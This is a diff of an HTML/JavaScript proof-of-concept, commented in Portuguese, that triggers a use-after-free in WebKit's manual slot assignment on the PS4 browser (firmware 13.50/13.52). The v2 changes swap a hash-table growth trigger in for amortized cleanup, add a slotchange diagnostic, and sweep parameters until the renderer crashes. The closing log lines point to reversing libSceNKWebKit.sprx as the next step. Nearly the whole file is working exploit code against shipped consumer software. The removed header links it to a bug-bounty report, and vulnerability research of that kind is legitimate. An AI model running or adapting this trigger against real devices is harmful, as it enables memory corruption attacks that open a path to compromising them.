@@ -1,64 +1,69 @@
 <!DOCTYPE html>
 <!--
-  PoC: UAF em ManualSlotAssignment::slotManualAssignmentDidChange
+  PoC v2: UAF em ManualSlotAssignment::slotManualAssignmentDidChange
   Vulnerabilidade: WebKit commit 0bab5af (rdar://179729192)
   Alvo: PS4 FW 13.50 / 13.52 — libSceNKWebKit.sprx (AppleWebKit/605.1.15)
-  Autor: Leandro — Sony HackerOne Bug Bounty
 
-  ═══════════════════════════════════════════════════════════════════
-  MECANISMO DO UAF
-  ═══════════════════════════════════════════════════════════════════
+  v1 (1089 casos, sem crash) — causas identificadas:
+  ════════════════════════════════════════════════════════════
+  CAUSA A: targetSlot.addEventListener('slotchange') pode não propagar
+    para ShadowRoot::m_shouldFireSlotchangeEvent nessa versão do WebKit.
+    Sem isso, a linha 528 do PS4 (if (!shouldFireSlotchangeEvent()) return)
+    sai antes de scheduleSlotChangeEventIfNeeded → effectiveCurrent nunca
+    é derefenciado → sem crash visível.
+    FIX: listener adicionado diretamente em shadowRoot.
 
-  ManualSlotAssignment mantém m_slots como WeakHashMap<HTMLSlotElement, Slot>.
-  Cada Slot armazena cachedAssignment (Vector<WeakPtr<Node>>) inline no bucket.
+  CAUSA B: WeakHashMap do PS4 pode não ter operation counter / amortized
+    cleanup. O pump loop incrementa um contador que talvez não exista →
+    o rehash nunca é disparado → effectiveCurrent nunca fica stale.
+    FIX: trigger por crescimento de tabela via inserts novos durante tearDown.
 
-  Em slotManualAssignmentDidChange() [SlotAssignment.cpp:510]:
-    auto effectiveCurrent = assignedNodesForSlot(slot, shadowRoot);
-    // ^ retorna const Vector<...>* → ponteiro BRUTO para cachedAssignment
-    //   dentro do bucket array do WeakHashMap
+  ESTRATÉGIA v2 (Trigger por Crescimento de Tabela):
+  ════════════════════════════════════════════════════════════
+  Todos os slots criados ANTES do listener em shadowRoot:
+    → addSlotElementByName retorna cedo (m_shouldFireSlotchangeEvent = false)
+    → assignedNodesForSlot NÃO é chamado → slots NÃO inseridos em m_slots
 
-  Depois, na linha 525:
-    RenderTreeUpdater::tearDownRenderersAfterSlotChange(*shadowRoot.host());
-    // ^ traversal da composed tree via ComposedTreeIterator
-    //   → visita otherSlot → chama assignedNodesForSlot(otherSlot, ...)
-    //   → m_slots.ensure(otherSlot) → incrementa operation counter
-    //   → se counter cruzar threshold: amortized cleanup
-    //     → sweep de entradas WeakPtr-null (ghost slots coletados pelo GC)
-    //     → rehash → bucket array antigo é FREED
-    //   effectiveCurrent aponta para memória liberada
+  Listener adicionado ao shadowRoot DEPOIS dos slots:
+    → ShadowRoot::didAddEventListenerForEventType('slotchange')
+    → m_shouldFireSlotchangeEvent = true ← diretamente no ShadowRoot
 
-  Na linha 532 (scheduleSlotChangeEventIfNeeded):
-    if (effectivePrevious.size() != (effectiveCurrent ? effectiveCurrent->size() : 0))
-    //                                                   ^^^^^^^^^^^^^^^^^^^^^^^^^^^
-    //                                                   DEREF DE PONTEIRO STALE → UAF
+  targetSlot.assign(childA) com shouldFireSlotchangeEvent = true:
+    → slotManualAssignmentDidChange → ensure(targetSlot) → 1ª entrada em m_slots
 
-  ═══════════════════════════════════════════════════════════════════
-  PRÉ-CONDIÇÕES PARA O CRASH
-  ═══════════════════════════════════════════════════════════════════
+  Trigger targetSlot.assign(newChild):
+    → effectiveCurrent = raw ptr para targetSlot→cachedAssignment no bucket
+    → tearDownRenderersAfterSlotChange → ComposedTreeIterator visita:
+        otherSlot → ensure(otherSlot) → NEW INSERT → 2ª entrada
+        fillerSlot0 → NEW INSERT → 3ª entrada
+        fillerSlot1 → NEW INSERT → 4ª entrada
+        fillerSlot2 → NEW INSERT → 5ª entrada → GROWTH (capacidade 8→16)
+          → WTF::HashTable::expand() → novo bucket alocado
+          → bucket antigo FREED → effectiveCurrent aponta para memória freed
+    → shouldFireSlotchangeEvent = true → não sai na linha 528
+    → affectedSlots.isEmpty() = true (newChild virgem) → Path A
+    → scheduleSlotChangeEventIfNeeded → effectiveCurrent->size() → UAF/CRASH
 
-  1. Ghost slots → acumula entradas WeakPtr-null no m_slots após GC
-  2. Pump counter → avança operation counter próximo ao threshold (≈ 2 * table_size)
-  3. GC → nula WeakPtr keys dos ghost slots no bucket array
-  4. Layout pass → host tem RenderObject (tearDown só traversa se houver renderer)
-  5. slotchange listener → shouldFireSlotchangeEvent() = true
-     (sem listener: linha 528 retorna antes de scheduleSlotChangeEventIfNeeded)
-  6. newChild virgem (nunca atribuído) → affectedSlots.isEmpty() = true
-     → Path A: scheduleSlotChangeEventIfNeeded() invocada diretamente [L532]
+  Capacidade WTF::HashTable (típico): inicial 8, threshold 50%.
+  5ª entrada = 1 (targetSlot pre-existente) + 4 novos durante tearDown.
+  varredura fillerCount 1..20 cobre todas as variações de capacidade inicial.
 
-  ═══════════════════════════════════════════════════════════════════
+  ESTRATÉGIA v1-FIX (Amortized Cleanup + listener corrigido):
+  ════════════════════════════════════════════════════════════
+  Mantida como fallback: ghost slots + pump, mas agora com listener
+  em shadowRoot em vez de targetSlot.
 -->
 <html>
 <head>
   <meta charset="utf-8">
-  <title>PS4 UAF — ManualSlotAssignment WeakHashMap rehash [0bab5af]</title>
+  <title>PS4 ManualSlotAssignment UAF v2 [0bab5af]</title>
 </head>
 <body>
 <pre id="log"></pre>
 <script>
 
 // ───────────────────────────────────────────────────────────────
-// GC (gc.js) — pressão de memória via recursão JS para forçar
-// coleta dos HTMLSlotElement dos ghost slots e nular WeakPtr keys
+// GC (gc.js)
 // ───────────────────────────────────────────────────────────────
 function gc() {
     function gcRec(n) {
@@ -72,166 +77,229 @@ function gc() {
         gcRec(10);
 }
 
-// ───────────────────────────────────────────────────────────────
-// Log
-// ───────────────────────────────────────────────────────────────
 const logEl = document.getElementById('log');
 function log(msg) {
     logEl.textContent += msg + '\n';
     console.log(msg);
 }
 
-// ───────────────────────────────────────────────────────────────
-// setup(ghosts, pumps)
+// ═══════════════════════════════════════════════════════════════
+// DIAGNÓSTICO — testa se shadowRoot.addEventListener('slotchange')
+// ativa shouldFireSlotchangeEvent() e se scheduleSlotChangeEventIfNeeded
+// é invocada (detectado pelo disparo do evento slotchange).
 //
-// ghosts : nº de slots inseridos+removidos para popular m_slots
-//          com entradas cujas WeakPtr keys ficam null após GC.
-//          Determina o tamanho da tabela e, portanto, o threshold
-//          do amortized cleanup (≈ 2 * ghosts após último sweep).
+// Resultado interpretado em setTimeout(500ms) no final do script.
+// ═══════════════════════════════════════════════════════════════
+let diagFired = false;
+{
+    const dHost = document.body.appendChild(document.createElement('div'));
+    const dSR   = dHost.attachShadow({ mode: 'open', slotAssignment: 'manual' });
+    const dSlot = dSR.appendChild(document.createElement('slot'));
+
+    // Listener no shadowRoot (a chamada de diagnóstico)
+    dSR.addEventListener('slotchange', function() { diagFired = true; });
+
+    const dC1 = dHost.appendChild(document.createElement('span'));
+    dSlot.assign(dC1);            // assign inicial (effectivePrevious = [])
+    document.body.offsetHeight;  // render para o host ter RenderObject
+
+    const dC2 = dHost.appendChild(document.createElement('span'));
+    dSlot.assign(dC2);            // reatribuição → entra em slotManualAssignmentDidChange
+    //                               → se shouldFireSlotchangeEvent = true →
+    //                                 scheduleSlotChangeEventIfNeeded dispara slotchange
+    dHost.remove();
+}
+
+// ═══════════════════════════════════════════════════════════════
+// ESTRATÉGIA A — Trigger por crescimento de tabela
 //
-// pumps  : nº de assignedNodes() em targetSlot para avançar o
-//          operation counter até próximo do threshold de rehash.
-//          Cada chamada faz m_slots.ensure() → +1 no counter.
-//
-// Cada caso tem seu próprio shadow root (seu próprio m_slots),
-// então um único gc() global anula os ghost slots de todos os
-// casos ao mesmo tempo — evita O(n²) de GCs individuais.
-// ───────────────────────────────────────────────────────────────
-function setup(ghosts, pumps) {
+// Todos os slots criados ANTES do listener → NOT em m_slots.
+// Durante tearDown, ensure() inserirá cada slot pela primeira vez
+// → load factor excedido → growth → bucket antigo FREED → UAF.
+// ═══════════════════════════════════════════════════════════════
+function setupA(fillerCount) {
     const host = document.body.appendChild(document.createElement('div'));
-    const shadowRoot = host.attachShadow({ mode: 'open', slotAssignment: 'manual' });
+    const sr   = host.attachShadow({ mode: 'open', slotAssignment: 'manual' });
 
-    // Dois slots reais no shadow root
-    const targetSlot = shadowRoot.appendChild(document.createElement('slot'));
-    const otherSlot  = shadowRoot.appendChild(document.createElement('slot'));
+    // ── Slots adicionados ANTES do listener ──────────────────────
+    // m_shouldFireSlotchangeEvent = false → addSlotElementByName retorna cedo
+    // → assignedNodesForSlot NÃO é chamado → slots NÃO em m_slots
+    const targetSlot = sr.appendChild(document.createElement('slot'));
+    const otherSlot  = sr.appendChild(document.createElement('slot'));
 
-    // Dois filhos atribuídos: garante cachedAssignment não-vazio em ambos os slots.
-    // otherSlot precisa de assignedNodes não-vazio para que o ComposedTreeIterator
-    // em tearDownRenderersAfterSlotChange o visite e re-entre em assignedNodesForSlot.
+    // Filler slots com fallback content (text node) para garantir que
+    // tenham renderer e sejam visitados pelo ComposedTreeIterator em tearDown.
+    // Quanto mais fillers, maior a chance de cruzar o load factor.
+    for (let i = 0; i < fillerCount; i++) {
+        const f = sr.appendChild(document.createElement('slot'));
+        // Fallback: um text node — garante renderer sem assign()
+        f.appendChild(document.createTextNode('\u200b'));
+    }
+
+    // ── Listener adicionado ao shadowRoot ────────────────────────
+    // ShadowRoot::didAddEventListenerForEventType('slotchange')
+    // → m_shouldFireSlotchangeEvent = true (diretamente no ShadowRoot,
+    //   sem depender de propagação de elemento filho)
+    sr.addEventListener('slotchange', function() {});
+
+    // ── assign APÓS listener ──────────────────────────────────────
+    // slotManualAssignmentDidChange → assignedNodesForSlot(targetSlot)
+    // → m_slots.ensure(targetSlot) → 1ª ENTRADA inserida em m_slots
+    // m_slots = { targetSlot: Slot{cachedAssignment=[childA]} }
+    const childA = host.appendChild(document.createElement('span'));
+    targetSlot.assign(childA);
+
+    // otherSlot: NÃO recebe assign → NÃO está em m_slots
+    // Fallback do otherSlot: um span para garantir renderer
+    otherSlot.appendChild(document.createElement('span'));
+
+    return { host, targetSlot };
+}
+
+function triggerA({ host, targetSlot }) {
+    // 1. effectiveCurrent = assignedNodesForSlot(targetSlot)
+    //    → m_slots.ensure(targetSlot) → retorna entrada EXISTENTE
+    //    → raw ptr para Slot.cachedAssignment no bucket array (1 entrada)
+    //
+    // 2. tearDownRenderersAfterSlotChange(*host):
+    //    ComposedTreeIterator visita slots no shadow root:
+    //      ensure(otherSlot)    → NEW INSERT (2ª entrada)
+    //      ensure(fillerSlot0)  → NEW INSERT (3ª entrada)
+    //      ensure(fillerSlot1)  → NEW INSERT (4ª entrada)
+    //      ensure(fillerSlot2)  → NEW INSERT (5ª entrada)
+    //                             → 5 > 4 (50% de capacidade=8) → GROWTH
+    //                             → HashTable::expand() → novo bucket alocado
+    //                             → bucket antigo FREED
+    //                             → effectiveCurrent → PONTEIRO STALE
+    //
+    // 3. shouldFireSlotchangeEvent = true → não sai em L528
+    // 4. affectedSlots.isEmpty() = true (newChild nunca atribuído antes)
+    // 5. scheduleSlotChangeEventIfNeeded():
+    //    effectiveCurrent->size() → deref de ponteiro stale → UAF/CRASH
+
+    const newChild = host.appendChild(document.createElement('span'));
+    targetSlot.assign(newChild); // ← UAF aqui
+    host.remove();
+}
+
+log('[*] === ESTRATÉGIA A: crescimento de tabela via inserts ===');
+log('[*] Construindo casos (fillerCount 1..20)...');
+
+const casesA = [];
+for (let f = 1; f <= 20; f++) {
+    casesA.push(setupA(f));
+}
+
+log('[*] Casos A construídos: ' + casesA.length);
+
+// Layout pass: todos os hosts recebem RenderObject.
+// tearDownRenderersAfterSlotChange só traversa a composed tree se
+// o host tiver um RenderObject — sem isso o ComposedTreeIterator
+// não visita os slots e nenhum ensure() reentrant é chamado.
+document.body.offsetHeight;
+log('[*] Layout pass A concluído — renderers criados');
+
+log('[*] Iniciando triggers A...');
+let doneA = 0;
+for (const c of casesA) {
+    triggerA(c);
+    doneA++;
+}
+log('[!] Estratégia A: ' + doneA + ' triggers sem crash JS detectado');
+
+// ═══════════════════════════════════════════════════════════════
+// ESTRATÉGIA B — Amortized cleanup com listener corrigido (v1 fix)
+//
+// Mesma lógica do v1 (ghost slots + pump counter) mas com o listener
+// adicionado ao shadowRoot em vez de ao targetSlot — corrige a causa A.
+// ═══════════════════════════════════════════════════════════════
+function setupB(ghosts, pumps) {
+    const host = document.body.appendChild(document.createElement('div'));
+    const sr   = host.attachShadow({ mode: 'open', slotAssignment: 'manual' });
+
+    const targetSlot = sr.appendChild(document.createElement('slot'));
+    const otherSlot  = sr.appendChild(document.createElement('slot'));
+
     const childA = host.appendChild(document.createElement('span'));
     const childB = host.appendChild(document.createElement('span'));
     targetSlot.assign(childA);
     otherSlot.assign(childB);
 
-    // slotchange listener em targetSlot:
-    //   shouldFireSlotchangeEvent() precisa retornar true para que
-    //   scheduleSlotChangeEventIfNeeded() seja chamada [SlotAssignment.cpp:528].
-    //   Sem este listener, o código retorna antes do deref do ponteiro stale.
-    targetSlot.addEventListener('slotchange', function() {});
+    // FIX v2: listener no shadowRoot (não no slot filho)
+    sr.addEventListener('slotchange', function() {});
 
-    // Ghost slots: append+remove imediato → HTMLSlotElement destruído após GC
-    // → entrada em m_slots com WeakPtr key = null após coleta
-    // → disponível para sweep no próximo amortized cleanup do WeakHashMap
+    // Ghost slots adicionados APÓS o listener:
+    // shouldFireSlotchangeEvent = true → addSlotElementByName chama
+    // assignedNodesForSlot → m_slots.ensure(ghost) → ghost INSERIDO em m_slots
+    // Após GC: WeakPtr key = null → entrada "morta" no bucket array
     for (let i = 0; i < ghosts; i++) {
-        shadowRoot.appendChild(document.createElement('slot')).remove();
+        sr.appendChild(document.createElement('slot')).remove();
     }
 
-    return { host, shadowRoot, targetSlot, pumps };
+    return { host, targetSlot, pumps };
 }
 
-// ───────────────────────────────────────────────────────────────
-// trigger({ host, shadowRoot, targetSlot, pumps })
-//
-// Fluxo de execução esperado:
-//   1. pump: targetSlot.assignedNodes() × pumps
-//      → cada call: m_slots.ensure(targetSlot) → counter++
-//      → counter chega próximo ao threshold sem cruzar
-//
-//   2. newChild criado como filho de host (nunca atribuído):
-//      → manuallyAssignedSlot() == null → affectedSlots fica vazio
-//      → setManuallyAssignedSlot(&targetSlot) chamado [L506]
-//      → ++m_slottableVersion invalida cache [L509]
-//      → effectiveCurrent = assignedNodesForSlot(targetSlot)
-//        → m_slots.ensure(targetSlot) + recomputa cache com newChild
-//        → retorna &cachedAssignment (non-null, ponteiro bruto no bucket)
-//
-//   3. tearDownRenderersAfterSlotChange [L525]:
-//      → ComposedTreeIterator visita otherSlot
-//      → otherSlot->assignedNodes() → ManualSlotAssignment::assignedNodesForSlot
-//      → m_slots.ensure(otherSlot) → counter++ → THRESHOLD CRUZADO
-//      → amortized cleanup: sweep entradas WeakPtr-null (ghost slots coletados)
-//      → rehash: aloca novo bucket array, libera o antigo
-//      → effectiveCurrent aponta para o bucket array LIBERADO
-//
-//   4. shouldFireSlotchangeEvent() = true [L528] (listener presente)
-//      → affectedSlots.isEmpty() = true [L531] (newChild virgem)
-//      → scheduleSlotChangeEventIfNeeded() [L532]
-//      → effectiveCurrent->size() → DEREF DE PONTEIRO STALE → UAF/CRASH
-// ───────────────────────────────────────────────────────────────
-function trigger({ host, targetSlot, pumps }) {
-    // Avança o operation counter até próximo do threshold
+function triggerB({ host, targetSlot, pumps }) {
+    // pump: incrementa operation counter do WeakHashMap (se existir)
     for (let i = 0; i < pumps; i++) {
         targetSlot.assignedNodes();
     }
-
-    // newChild virgem: manuallyAssignedSlot() == null → affectedSlots fica vazio
-    // → scheduleSlotChangeEventIfNeeded invocada diretamente (Path A, L532)
     const newChild = host.appendChild(document.createElement('span'));
-    targetSlot.assign(newChild); // ← dispara slotManualAssignmentDidChange → UAF
-
-    // host.remove(): força teardown final do renderer — maximiza pressão
-    // para o compositor liberar RenderObjects ainda pendentes
+    targetSlot.assign(newChild); // ← UAF se amortized cleanup ativo
     host.remove();
 }
 
-// ───────────────────────────────────────────────────────────────
-// Main — varredura de (ghosts, pumps)
-//
-// Threshold do WeakHashMap é resetado para 2 * table_size após cada
-// sweep. Com ~ghosts entradas na tabela, o threshold fica próximo de
-// 2 * ghosts. A banda [ghosts, ghosts * 3] bracketa esse valor para
-// compensar entradas extras inseridas durante o setup (childA, childB,
-// os dois slots reais) e os pumps do addSlotElementByName.
-//
-// Todos os casos são construídos ANTES do gc() para que um único
-// gc() global nule os ghost slots de todos os shadow roots de uma vez.
-// Um único layout pass (offsetHeight) garante que todos os hosts
-// têm RenderObject antes dos triggers — sem ele tearDown não traversa.
-// ───────────────────────────────────────────────────────────────
-log('[*] Construindo casos de teste...');
+log('[*] === ESTRATÉGIA B: amortized cleanup (v1 + fix listener) ===');
+log('[*] Construindo casos B (ghosts 20..100, pumps ghosts..ghosts×3)...');
 
-const cases = [];
-for (let ghosts = 20; ghosts <= 100; ghosts += 10) {
-    // pumps ∈ [ghosts, ghosts*3]: bracketa o threshold ≈ 2 * ghosts
-    for (let pumps = ghosts; pumps <= ghosts * 3; pumps++) {
-        cases.push(setup(ghosts, pumps));
+const casesB = [];
+for (let g = 20; g <= 100; g += 10) {
+    for (let p = g; p <= g * 3; p++) {
+        casesB.push(setupB(g, p));
     }
 }
 
-log('[*] Casos construídos: ' + cases.length);
-
-// Layout pass único: cria RenderObject para todos os hosts de uma vez.
-// tearDownRenderersAfterSlotChange só faz traversal se o host tiver
-// renderer — sem isso o ComposedTreeIterator não visita otherSlot
-// e o rehash nunca é acionado.
+log('[*] Casos B construídos: ' + casesB.length);
 document.body.offsetHeight;
-log('[*] Layout pass concluído — renderers criados');
+log('[*] Layout pass B concluído');
 
-// GC global: nula WeakPtr keys de todos os ghost slots em todos os casos.
-// Executado DEPOIS do layout pass e ANTES dos triggers para garantir
-// que os buckets WeakPtr-null estão disponíveis para o cleanup.
 log('[*] Forçando GC para nular WeakPtr keys dos ghost slots...');
 gc();
 log('[*] GC concluído');
 
-// Dispara todos os casos — crash deve ocorrer dentro de trigger()
-// durante o deref de effectiveCurrent após o rehash de m_slots
-log('[*] Iniciando triggers...');
-
-let i = 0;
-for (const testCase of cases) {
-    trigger(testCase);
-    i++;
+log('[*] Iniciando triggers B...');
+let doneB = 0;
+for (const c of casesB) {
+    triggerB(c);
+    doneB++;
 }
+log('[!] Estratégia B: ' + doneB + ' triggers sem crash JS detectado');
 
-// Chegar aqui significa que nenhum caso crashou nesta execução.
-// Possíveis motivos no PS4:
-//   - GC não coletou todos os ghost slots (aumentar pressão ou rodar 2x)
-//   - Operation counter não cruzou o threshold (expandir banda de pumps)
-//   - Renderer não foi criado (verificar document.body.offsetHeight)
-log('[!] ' + i + ' casos executados — sem crash detectado pelo runtime JS.');
-log('[!] Se o PS4 recarregou a página, o crash nativo ocorreu no renderer.');
+// ═══════════════════════════════════════════════════════════════
+// RESULTADO DO DIAGNÓSTICO — avaliado após 500ms para capturar
+// eventos slotchange que são despachados de forma assíncrona.
+// ═══════════════════════════════════════════════════════════════
+setTimeout(function() {
+    log('');
+    log('[*] === RESULTADO DO DIAGNÓSTICO ===');
+    if (diagFired) {
+        log('[+] slotchange disparou → shadowRoot listener ativo');
+        log('[+] shouldFireSlotchangeEvent = true (Causa A descartada)');
+        log('[+] scheduleSlotChangeEventIfNeeded foi invocada');
+        log('[+] Se não houve crash: rehash não ocorreu (Causa B confirma)');
+        log('[+] WeakHashMap do PS4 provavelmente sem amortized cleanup');
+        log('[+] Estratégia A (crescimento) é a abordagem correta — testar resultado acima');
+    } else {
+        log('[-] slotchange NÃO disparou');
+        log('[-] shouldFireSlotchangeEvent = false em AMBAS as estratégias');
+        log('[-] Listener em shadowRoot não ativou m_shouldFireSlotchangeEvent');
+        log('[-] Próximo passo: analisar ShadowRoot::shouldFireSlotchangeEvent() no binário');
+        log('[-] Offset em libSceNKWebKit.sprx — buscar xref para "slotchange" string');
+    }
+}, 500);
 
+log('');
+log('[*] Aguardando resultado do diagnóstico...');
 </script>
 </body>
 </html>
